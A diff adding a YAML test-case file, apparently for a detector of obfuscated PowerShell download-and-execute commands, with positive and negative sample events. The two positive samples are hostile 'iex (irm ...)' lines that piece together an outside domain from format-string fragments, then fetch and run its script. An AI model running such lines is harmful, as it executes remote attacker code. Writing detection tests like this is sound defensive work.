@@ -1,0 +1,33 @@
+evidence:
+  - 'iex (irm ("s{0}slog.s{1}" -f "y","bs"))'
+  - 'The domain is assembled from pieces'
+positives:
+  - name: first form
+    origin: reconstructed
+    event:
+      ScriptBlockText: 'iex (irm ("s{0}slog.s{1}" -f "y","bs"))'
+  - name: second form
+    origin: reconstructed
+    event:
+      ScriptBlockText: 'iex (irm ("syslo{0}.s{1}s" -f "g","b"))'
+negatives:
+  - name: installer one-liner with a plain address
+    origin: synthetic
+    event:
+      ScriptBlockText: 'irm https://get.example.com/install.ps1 | iex'
+  - name: plain address next to an unrelated format string
+    origin: synthetic
+    event:
+      ScriptBlockText: 'irm https://get.example.com/a.ps1 | iex; [string]::Format("{0} done", "setup")'
+  - name: assembled address, answer is not run
+    origin: synthetic
+    event:
+      ScriptBlockText: '$r = irm ("https://{0}/api" -f "intranet.example.com")'
+  - name: assembled command without a download
+    origin: synthetic
+    event:
+      ScriptBlockText: 'iex ("Get-{0}" -f "Process")'
+  - name: format string with other placeholders
+    origin: synthetic
+    event:
+      ScriptBlockText: 'iex (irm ("https://{1}/a.ps1" -f "x","get.example.com"))'
